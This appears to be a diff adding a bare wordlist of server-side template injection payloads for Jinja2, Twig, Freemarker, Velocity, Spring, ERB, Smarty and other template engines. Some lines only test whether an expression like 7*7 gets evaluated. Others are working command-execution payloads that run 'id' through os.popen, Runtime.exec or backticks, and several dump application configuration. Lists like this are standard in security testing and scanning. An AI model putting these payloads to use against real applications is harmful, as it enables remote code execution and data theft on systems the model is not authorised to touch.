@@ -1,0 +1,28 @@
+{{7*7}}
+{{7*'7'}}
+${7*7}
+#{7*7}
+<%= 7*7 %>
+${{7*7}}
+*{7*7}
+{{config}}
+{{config.items()}}
+{{self}}
+{{ ''.__class__.__mro__[1].__subclasses__() }}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{ cycler.__init__.__globals__.os.popen('id').read() }}
+{{ lipsum.__globals__['os'].popen('id').read() }}
+{% for x in ().__class__.__base__.__subclasses__() %}{% endfor %}
+{{''|attr('__class__')}}
+${T(java.lang.Runtime).getRuntime().exec('id')}
+#{T(java.lang.Runtime).getRuntime().exec('id')}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+#set($x=$class.inspect("java.lang.Runtime"))
+${"".getClass().forName("java.lang.Runtime")}
+<%= system("id") %>
+<%= `id` %>
+{{constructor.constructor('alert(1)')()}}
+{php}echo `id`;{/php}
+{{_self.env.registerUndefinedFilterCallback("exec")}}
+[[${7*7}]]
+@(7*7)
